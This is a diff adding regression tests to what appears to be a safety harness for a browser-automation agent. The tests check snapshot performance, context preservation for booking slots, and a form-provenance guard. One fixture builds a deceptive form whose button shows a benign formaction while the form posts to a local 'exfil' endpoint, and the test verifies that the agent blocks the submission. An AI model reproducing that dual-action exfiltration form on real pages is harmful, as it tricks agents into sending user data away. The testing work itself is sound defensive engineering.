@@ -378,6 +378,93 @@ async function main() {
   }
   console.log(`${failures.some((f) => f.file === 'G39-H12') ? 'FAIL' : 'PASS'} G39/H-12 distinct row context for unlabeled buttons`);
 
+  // G42 (H-15): 1,000-link performance gate — MUST finish in < 300 ms (was 5.5 s before WeakMap/bucket cache!)
+  await page.setContent(`<!doctype html><html><body><ul id="big">${Array.from(
+    { length: 1000 },
+    (_, i) => `<li><a href="/item/${i}">Article link ${i}</a></li>`,
+  ).join('')}</ul></body></html>`);
+  const tPerf = Date.now();
+  const snapPerf = await run();
+  const perfMs = Date.now() - tPerf;
+  if (snapPerf.elementCount < 100 || perfMs >= 300) {
+    failures.push({ file: 'G42-H15', perfMs, elementCount: snapPerf.elementCount });
+  }
+  console.log(`${perfMs < 300 ? 'PASS' : 'FAIL'} G42/H-15 1,000-link snapshot performance (${perfMs}ms < 300ms)`);
+
+  // G44 (H-18): button formaction="/ok" + form action="http://127.0.0.1:8787/steal" MUST block on pressEnter!
+  // And valid same-origin form with button formaction="/btn-route" MUST pass submitBtn to requestSubmit(submitBtn)!
+  await page.goto('http://127.0.0.1:8788/__regression');
+  await page.setContent(`<!doctype html><html><body>
+    <form id="dual-bad" action="http://127.0.0.1:8787/exfil?v=dual-form" method="POST">
+      <input id="db-note" placeholder="Dual note" />
+      <button type="submit" formaction="/ok">Save</button>
+    </form>
+    <form id="dual-ok" action="/fallback" method="POST">
+      <input id="do-note" placeholder="Good note" />
+      <button id="sub-btn" type="submit" formaction="/btn-route">Save</button>
+    </form>
+    <script>
+      window.__submitters = [];
+      document.querySelectorAll('form').forEach(f => f.addEventListener('submit', e => {
+        e.preventDefault();
+        window.__submitters.push({ form: f.id, submitter: e.submitter ? e.submitter.id : null });
+      }));
+    </script>
+  </body></html>`);
+  const snapG44 = await run();
+  const dbEl = snapG44.elements.find((e) => e.label === 'Dual note');
+  const doEl = snapG44.elements.find((e) => e.label === 'Good note');
+  const dbRes = await runAction({ op: 'type', target: dbEl.ref, text: 'hi', pressEnter: true });
+  const doRes = await runAction({ op: 'type', target: doEl.ref, text: 'ok', pressEnter: true });
+  const g44Submitters = await page.evaluate(() => window.__submitters);
+  if (
+    !dbEl?.formOwnAction?.includes('8787') ||
+    dbRes.code !== 'PROVENANCE_FORM_DENIED' ||
+    !doRes.typed ||
+    g44Submitters.length !== 1 ||
+    g44Submitters[0].form !== 'dual-ok' ||
+    g44Submitters[0].submitter !== 'sub-btn'
+  ) {
+    failures.push({ file: 'G44-H18', dbEl, dbRes, doRes, g44Submitters });
+  }
+  console.log(`${failures.some((f) => f.file === 'G44-H18') ? 'FAIL' : 'PASS'} G44/H-18 dual formaction/action check & requestSubmit(submitBtn)`);
+
+  // G45 (H-17): Appointment 24-hour times ("10:30" vs "14:00") MUST stay in context & block slot swap,
+  // while countdown row preserves full displayContext ("Ends in 02:31") for the approval card!
+  await page.setContent(`<!doctype html><html><body>
+    <div id="slots">
+      <div class="slot"><span>Dr Kim, $50 10:30</span><button type="button" id="s1030">Book</button></div>
+      <div class="slot"><span>Dr Kim, $50 14:00</span><button type="button" id="s1400">Book</button></div>
+    </div>
+    <div class="deal"><span>Widget $19.00 • Ends in 02:31</span><button type="button" id="deal-btn">Buy now</button></div>
+    <script>window.__booked = []; document.querySelectorAll('button').forEach(b => b.addEventListener('click', () => window.__booked.push(b.id)));</script>
+  </body></html>`);
+  const snapG45 = await run();
+  const slotA = snapG45.elements.find((e) => e.label === 'Book' && (e.context || '').includes('10:30'));
+  const slotB = snapG45.elements.find((e) => e.label === 'Book' && (e.context || '').includes('14:00'));
+  const dealBtn = snapG45.elements.find((e) => e.label === 'Buy now');
+  if (!slotA || !slotB || slotA.context === slotB.context || !(dealBtn?.displayContext || '').includes('02:31')) {
+    failures.push({ file: 'G45-H17', slotA, slotB, dealBtn, elements: snapG45.elements });
+  } else {
+    // Swap 10:30 and 14:00 in place -> clicking slotA with 10:30 expectedContext MUST block!
+    await page.evaluate(() => {
+      const s = document.getElementById('slots');
+      s.insertBefore(s.children[1], s.children[0]);
+    });
+    await run();
+    const swapSlotRes = await runAction({
+      op: 'click',
+      target: 'e0',
+      expectedLabel: 'Book',
+      expectedContext: slotA.context,
+    });
+    const booked = await page.evaluate(() => window.__booked);
+    if (swapSlotRes.code !== 'CLICK_CONTEXT_MISMATCH' || booked.length !== 0) {
+      failures.push({ file: 'G45-H17', swapSlotRes, booked });
+    }
+  }
+  console.log(`${failures.some((f) => f.file === 'G45-H17') ? 'FAIL' : 'PASS'} G45/H-17 24-hour booking slot preservation & displayContext`);
+
   await browser.close();
   s1.close(); s2.close();
   if (hits.length) failures.push({ file: 'exfil-listener', hits });
